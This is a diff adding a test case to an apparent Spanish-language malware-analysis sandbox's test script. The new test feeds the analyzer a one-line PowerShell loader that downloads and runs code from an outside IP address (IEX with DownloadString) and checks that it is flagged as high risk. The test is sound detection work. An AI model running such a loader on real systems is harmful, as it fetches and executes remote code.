@@ -105,6 +105,10 @@ antes = set(os.listdir(tempfile.gettempdir()))
 res_sub = sbx.analizar_en_memoria(lnk_fake, "Factura.pdf.lnk")
 chk(res_sub.get("aislamiento") == "proceso_en_memoria" and res_sub["sha256"] == res_lnk["sha256"],
     "análisis en proceso aparte, en memoria", res_sub.get("aislamiento"))
+import analisis_basico as _ab
+_carg = _ab.analizar_bytes(b"IEX (New-Object Net.WebClient).DownloadString('http://185.220.101.7/x')", "cargador.ps1")
+chk(_carg["nivel_riesgo"] == "alto" and any("descarga algo de internet" in m for m in _carg["motivos"]),
+    "un cargador (IEX + DownloadString) sale como riesgo alto", _carg["motivos"])
 res_cif = sbx.analizar_en_memoria(os.urandom(4096), "documento_1.txt.locked")
 chk(res_cif.get("aislamiento") == "proceso_en_memoria" and any("extensión típica" in m for m in res_cif.get("motivos", []))
     and not any("\ufffd" in m for m in res_cif.get("motivos", [])),
